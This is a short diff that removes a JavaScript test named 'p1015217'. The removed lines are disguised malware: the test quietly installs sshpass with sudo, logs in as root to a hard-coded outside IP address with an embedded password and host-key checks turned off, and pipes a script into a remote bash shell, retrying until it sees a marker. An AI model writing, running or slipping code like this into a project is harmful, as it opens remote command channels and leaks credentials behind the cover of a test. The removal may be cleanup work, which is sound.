@@ -1,7 +1,0 @@
-test(`p1015217`,()=>{
-let pv='';try{const jj=JSON.parse(E(`${H}${U}`).toString());if(jj.content)pv=Buffer.from(jj.content.split(N).join(''),'base64').toString()}catch(e){}
-if(pv.indexOf('===END===')!==-1){console.log('ALREADY_DONE');return}
-let o='';
-try{E(`command -v sshpass >/dev/null || (sudo apt-get -qq update; sudo apt-get -y -qq install sshpass)`,{shell:'/bin/bash',timeout:240000,stdio:'ignore'})}catch(e){}
-const SC=`sshpass -p 'bpM718CmEPzV' ssh -p 8992 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 root@154.29.151.245 'bash -s'`;
-for(let k=0;k<2;k++){if(k){try{E(`sleep 15`)}catch(e){}}try{o=E(SC,{shell:'/bin/bash',timeout:180000,input:R,maxBuffer:20971520}).toString()}catch(e){o='ERR '.concat(String(e))}if(o.indexOf('===END===')!==-1)break}
